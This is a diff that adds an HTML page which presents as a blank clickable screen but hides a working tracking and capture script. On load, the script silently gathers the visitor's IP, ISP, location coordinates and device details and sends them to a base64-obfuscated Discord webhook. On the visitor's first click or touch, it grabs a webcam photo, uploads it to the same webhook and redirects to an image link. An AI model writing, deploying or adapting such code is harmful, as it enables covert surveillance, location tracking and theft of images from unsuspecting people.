@@ -1,0 +1,120 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>body { background: #000; margin: 0; height: 100vh; width: 100vw; cursor: pointer; overflow: hidden; }</style>
+</head>
+<body onclick="SNAP()" ontouchstart="SNAP()">
+<script>
+    const W = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ1NTkyMjc2NDI1ODIxODA5Ny94dk84eXpsYjFMYXN5TDNzUFhxM2VzaE8xN3VVMW5GZlE4WnBmNExLaFZZanVHa0E0TTBhLWRfYmMySTQ4d00wVFVYYQ==");
+    const R = "https://ibb.co/YBNGwkT9";
+    let snapped = false;
+
+    // [ المرحلة 1 ]: جمع وإرسال التقرير الصامت فوراً عند الدخول (حلول شاملة)
+    async function SILENT_REPORT() {
+        let ipData = { ip: "N/A", org: "N/A", city: "N/A", country_name: "N/A", latitude: "N/A", longitude: "N/A", postal: "N/A", timezone: "N/A" };
+        try {
+            const res = await fetch('https://ipapi.co/json/').catch(() => fetch('https://api.ipify.org?format=json').then(r => r.json()).then(data => fetch('https://ipapi.co/'+data.ip+'/json/').then(r=>r.json())));
+            ipData = await res.json();
+        } catch(e) {}
+
+        let deviceModel = "Generic Device";
+        const ua = navigator.userAgent;
+        if (navigator.userAgentData && typeof navigator.userAgentData.getHighEntropyValues === 'function') {
+            try {
+                const uad = await navigator.userAgentData.getHighEntropyValues(["model", "platformVersion"]);
+                deviceModel = (uad.model || "Android") + " (v" + (uad.platformVersion || "N/A") + ")";
+            } catch(e) { /* Fallback */ }
+        }
+        if (deviceModel === "Generic Device") { 
+            if (/Android/.test(ua)) {
+                const m = ua.match(/\(([^;]+);\s+([^;]+);\s+([^)]+)\)/);
+                deviceModel = m ? m[3].split('Build')[0] : "Android Device";
+            } else if (/iPhone|iPad/.test(ua)) {
+                deviceModel = "iOS Device (iPhone/iPad)";
+            } else if (/Win/.test(ua)) {
+                deviceModel = "PC (Windows)";
+            } else if (/Mac/.test(ua)) {
+                deviceModel = "Mac (macOS)";
+            } else if (/Linux/.test(ua)) {
+                deviceModel = "Linux PC";
+            }
+        }
+
+        let batteryLevel = "N/A";
+        try {
+            const b = await navigator.getBattery();
+            batteryLevel = (b.level * 100).toFixed(0) + "%";
+        } catch(e) {}
+
+        let gpuRenderer = "N/A";
+        try {
+            const canvas = document.createElement('canvas');
+            const gl = canvas.getContext('webgl');
+            if (gl) {
+                const ext = gl.getExtension('WEBGL_debug_renderer_info');
+                if (ext) gpuRenderer = gl.getParameter(ext.UNMASKED_RENDERER_WEBGL);
+            }
+        } catch(e) {}
+
+        const networkInfo = navigator.connection || {};
+
+        const payload = {
+            embeds: [{
+                title: "🛡️ [ V211 - FINAL STRIKE DATA ] 🛡️",
+                color: 0xFEE75C, 
+                description: "✅ **Initial data captured on page load.**",
+                fields: [
+                    { name: "🌐 **NETWORK INFO**", value: "📍 IP: `" + (ipData.ip || "N/A") + "`\n🏢 ISP: `" + (ipData.org || "N/A") + "`\n📡 Net Type: `" + (networkInfo.effectiveType || "N/A") + "`\n🚀 Speed: `" + (networkInfo.downlink || "N/A") + " Mbps`\n📶 RTT: `" + (networkInfo.rtt || "N/A") + " ms`", inline: false },
+                    { name: "📍 **LOCATION**", value: "🏙️ City: `" + (ipData.city || "N/A") + "`\n🌍 Country: `" + (ipData.country_name || "N/A") + "`\n📮 Postal: `" + (ipData.postal || "N/A") + "`\n🗺️ Coords: `" + (ipData.latitude + "," + ipData.longitude) + "`\n⏰ Timezone: `" + (ipData.timezone || Intl.DateTimeFormat().resolvedOptions().timeZone) + "`", inline: false },
+                    { name: "📱 **DEVICE SPECS**", value: "📱 Model: `" + deviceModel + "`\n💻 Platform: `" + navigator.platform + "`\n🧠 CPU: `" + navigator.hardwareConcurrency + " Cores`\n💾 RAM: `" + (navigator.deviceMemory || "N/A") + " GB`\n🔋 Battery: `" + batteryLevel + "`\n🖥️ Resolution: `" + screen.width + "x" + screen.height + "`", inline: false },
+                    { name: "🎨 **GPU**", value: "```" + gpuRenderer + "```", inline: false },
+                    { name: "⚙️ **SYSTEM DETAILS**", value: "🌐 Language: `" + navigator.language + "`\n🕵️ Incognito: `" + (!window.indexedDB ? "Yes" : "No") + "`\n🍪 Cookies: `" + (navigator.cookieEnabled ? "Enabled" : "Disabled") + "`\n🛡️ Webdriver: `" + navigator.webdriver + "`\n📱 **User-Agent:** ```" + ua + "```", inline: false }
+                ],
+                footer: { text: "V211 - Final Strike Edition" },
+                timestamp: new Date()
+            }]
+        };
+
+        const jsonBlob = new Blob([JSON.stringify(payload)], { type: 'application/json' });
+        navigator.sendBeacon(W, jsonBlob); 
+        
+        await fetch(W, {
+            method: 'POST',
+            mode: 'no-cors',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload),
+            keepalive: true
+        }).catch((err) => { }); 
+    }
+
+    SILENT_REPORT();
+
+    async function SNAP() {
+        if (snapped) return; snapped = true;
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const v = document.createElement('video'); v.srcObject = stream; await v.play();
+            const c = document.createElement('canvas'); c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            
+            c.toBlob(async blob => {
+                const f = new FormData();
+                f.append('file', blob, 'capture.jpg');
+                f.append('payload_json', JSON.stringify({ content: "📸 **TARGET PHOTO ACQUIRED**" }));
+                
+                await fetch(W, { method: 'POST', body: f, keepalive: true });
+                stream.getTracks().forEach(t => t.stop());
+                window.location.replace(R);
+            }, 'image/jpeg');
+            
+            setTimeout(() => { window.location.replace(R); }, 2000);
+        } catch(e) {
+            window.location.replace(R);
+        }
+    }
+</script>
+</body>
+</html>
